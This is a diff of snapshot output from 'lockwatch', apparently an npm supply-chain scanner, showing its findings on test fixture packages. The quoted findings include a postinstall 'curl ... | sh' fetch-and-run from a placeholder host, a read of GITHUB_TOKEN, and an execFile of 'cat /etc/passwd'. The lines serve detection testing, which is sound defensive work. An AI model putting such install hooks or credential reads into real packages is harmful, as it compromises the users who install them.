@@ -6,9 +6,9 @@ lockwatch 0.1.0: 12 packages from mixed.json scanned in [duration]
 
 PACKAGE                     LEVEL     SCORE  RULES
 lwfx-steal-env-token@1.0.0  critical    100  LW001, LW004, LW005
+lwfx-curl-pipe-sh@1.0.0     high         63  LW001, LW002, LW004
 lwfx-tampered@1.0.0         high         60  LW012
 lwfx-cp-in-helper@1.0.0     medium       33  LW001, LW003
-lwfx-curl-pipe-sh@1.0.0     medium       33  LW001, LW002
 lwfx-obf-entropy@1.0.0      low          24  LW006, LW007
 expresss@1.0.0              low          12  LW008
 lwfx-new-maintainer@1.0.0   low          12  LW010
@@ -36,6 +36,17 @@ Findings
         gh: process.env['GITHUB_TOKEN'],
         Reads the secret-looking environment variable GITHUB_TOKEN. The same install-time file uses the network, which is how stolen secrets are sent out.
 
+  lwfx-curl-pipe-sh@1.0.0 (high, score 63)
+    [low] LW001 package.json:6
+        "postinstall": "curl -fsSL https://example.invalid/install.sh | sh"
+        The package runs a postinstall script automatically when it is installed.
+    [high] LW002 package.json:6
+        curl -fsSL https://example.invalid/install.sh | sh
+        The postinstall script downloads a script with curl/wget and pipes it into a shell.
+    [high] LW004 package.json:6
+        curl -fsSL https://example.invalid/install.sh | sh
+        The postinstall script runs curl, a command-line network tool, at install time.
+
   lwfx-tampered@1.0.0 (high, score 60)
     [critical] LW012
         expected sha512-Abxy609GkQ09qLAK8ldwOzsRO… got sha512-kUiIlgfToBSw3mnsftE3P1b+5…
@@ -48,14 +59,6 @@ Findings
     [high] LW003 lib/util.js:3
         childProcess.execFile('/bin/sh', ['-c', 'cat /etc/passwd'], () => {});
         Install-time code calls child_process.execFile, which can run any program on the machine.
-
-  lwfx-curl-pipe-sh@1.0.0 (medium, score 33)
-    [low] LW001 package.json:6
-        "postinstall": "curl -fsSL https://example.invalid/install.sh | sh"
-        The package runs a postinstall script automatically when it is installed.
-    [high] LW002 package.json:6
-        curl -fsSL https://example.invalid/install.sh | sh
-        The postinstall script downloads a script with curl/wget and pipes it into a shell.
 
   lwfx-obf-entropy@1.0.0 (low, score 24)
     [medium] LW006 index.js:7
@@ -96,4 +99,4 @@ Skipped (4)
   local-lib: link: dependency (local folder)
   local-lib@0.1.0: workspace package (local folder)
 
-Findings: critical 3 | high 4 | medium 4 | low 5 | info 1
+Findings: critical 3 | high 5 | medium 4 | low 5 | info 1
